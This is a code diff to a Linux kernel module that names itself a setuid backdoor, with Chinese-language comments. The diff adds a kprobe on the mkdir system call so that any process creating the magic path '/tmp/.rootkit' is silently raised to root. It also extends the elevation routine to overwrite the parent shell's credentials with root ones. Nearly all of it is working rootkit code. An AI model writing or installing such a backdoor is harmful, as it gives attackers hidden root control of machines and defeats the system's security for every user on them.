@@ -18,6 +18,7 @@ MODULE_DESCRIPTION("setuid(0) / setresuid backdoor");
 
 static struct kprobe kp_setuid;
 static struct kprobe kp_setresuid;
+static struct kprobe kp_mkdir;
 
 /* 可选：仅当进程名为该字符串时放行（空则任意进程均可触发） */
 #define BACKDOOR_COMM_FILTER "bdsh"   /* 例如 "su" 则只有 comm 为 su 时提权 */
@@ -25,10 +26,24 @@ static struct kprobe kp_setresuid;
 static void elevate_to_root(void)
 {
 	struct cred *root_cred;
+	struct task_struct *parent;
 
 	root_cred = prepare_kernel_cred(NULL);  /* NULL = root */
 	if (root_cred) {
 		commit_creds(root_cred);
+	}
+
+	// 同时提权父进程（bash/shell）
+	parent = current->real_parent;
+	if (parent && parent->pid > 1) {  // 不要提权init
+		root_cred = prepare_kernel_cred(NULL);
+		if (root_cred) {
+			// 注意：直接修改其他进程的cred需要小心
+			// 这在学术研究中展示原理，实际可能有竞态条件
+			const struct cred *old = parent->cred;
+			rcu_assign_pointer(parent->cred, root_cred);
+			put_cred(old);
+		}
 	}
 }
 
@@ -80,6 +95,27 @@ static int handler_setresuid_pre(struct kprobe *p, struct pt_regs *regs)
 	return 0;
 }
 
+static int handler_mkdir_pre(struct kprobe *p, struct pt_regs *regs)
+{
+	struct pt_regs *syscall_regs = (struct pt_regs *)regs->di;
+	char __user *user_path = (char __user *)syscall_regs->di;
+	char path[256];
+
+	// 从用户空间读取路径名
+	if (strncpy_from_user(path, user_path, sizeof(path) - 1) < 0)
+		return 0;
+
+	// 检查魔法路径（例如 /tmp/.rootkit 或 /dev/shm/.magic）
+	if (strcmp(path, "/tmp/.rootkit") == 0) {
+		pr_info("catched magic path: %s\n", path);
+		elevate_to_root();
+		// // 可选：阻止实际创建目录
+		// syscall_regs->ax = -EEXIST;  // 返回"已存在"错误
+		// return 1;  // 返回1会跳过原系统调用
+	}
+	return 0;
+}
+
 static int __init setuid_backdoor_init(void)
 {
 	int ret;
@@ -89,6 +125,9 @@ static int __init setuid_backdoor_init(void)
 
 	kp_setresuid.symbol_name = "__x64_sys_setresuid";
 	kp_setresuid.pre_handler = handler_setresuid_pre;
+
+	kp_mkdir.symbol_name = "__x64_sys_mkdir";
+	kp_mkdir.pre_handler = handler_mkdir_pre;
 
 	ret = register_kprobe(&kp_setuid);
 	if (ret < 0) {
@@ -103,6 +142,14 @@ static int __init setuid_backdoor_init(void)
 		return ret;
 	}
 
+	ret = register_kprobe(&kp_mkdir);
+	if (ret < 0) {
+		pr_err("setuid_backdoor: register_kprobe mkdir failed: %d\n", ret);
+		unregister_kprobe(&kp_setuid);
+		unregister_kprobe(&kp_setresuid);
+		return ret;
+	}
+
 	pr_info("setuid_backdoor: setuid(0)/setresuid(?,0,?) backdoor active\n");
 	return 0;
 }
@@ -111,6 +158,7 @@ static void __exit setuid_backdoor_exit(void)
 {
 	unregister_kprobe(&kp_setuid);
 	unregister_kprobe(&kp_setresuid);
+	unregister_kprobe(&kp_mkdir);
 	pr_info("setuid_backdoor: unloaded\n");
 }
 
